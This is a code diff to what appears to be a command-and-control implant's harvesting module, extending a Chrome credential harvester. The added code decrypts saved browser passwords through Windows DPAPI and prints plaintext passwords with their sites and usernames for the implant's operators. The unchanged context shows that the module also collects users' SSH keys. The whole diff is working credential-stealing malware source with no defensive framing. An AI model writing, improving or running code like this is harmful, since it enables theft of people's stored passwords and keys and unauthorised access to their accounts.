@@ -9,6 +9,8 @@ import tempfile
 from collections.abc import Iterator
 from contextlib import contextmanager
 
+from c2.modules._platform_data import unprotect
+
 
 @contextmanager
 def _snapshot_db(db_path: str) -> Iterator[sqlite3.Connection]:
@@ -100,6 +102,23 @@ def harvest_ssh_keys() -> str:
     return "\n\n".join(found) if found else "No SSH keys found"
 
 
+def _format_password_value(password_value: object) -> str:
+    """Decode a saved login password or report it as still-encrypted bytes.
+
+    Windows legacy DPAPI blobs can be decrypted through the shared platform
+    interface. When decryption is unavailable (Linux/macOS, modern AES-GCM,
+    malformed or empty data) the existing `[encrypted] N bytes` fallback is
+    kept so operators are never led to believe ciphertext is plaintext.
+    """
+    if not isinstance(password_value, (bytes, bytearray, memoryview)):
+        return "[encrypted] 0 bytes"
+    raw = bytes(password_value)
+    result = unprotect(raw)
+    if result.ok and result.value is not None:
+        return result.value
+    return f"[encrypted] {len(raw)} bytes"
+
+
 def harvest_chrome() -> str:
     """Collect Chrome/Chromium Login Data (encrypted SQLite)."""
     if sys.platform == "linux":
@@ -131,7 +150,8 @@ def harvest_chrome() -> str:
 
                 lines = [f"Chrome DB: {path} ({len(rows)} entries)"]
                 for url, username, password_value in rows:
-                    lines.append(f"  {url} | {username} | [encrypted] {len(password_value)} bytes")
+                    secret = _format_password_value(password_value)
+                    lines.append(f"  {url} | {username} | {secret}")
                 return "\n".join(lines)
             except Exception as e:
                 return f"Chrome harvest failed ({path}): {e}"
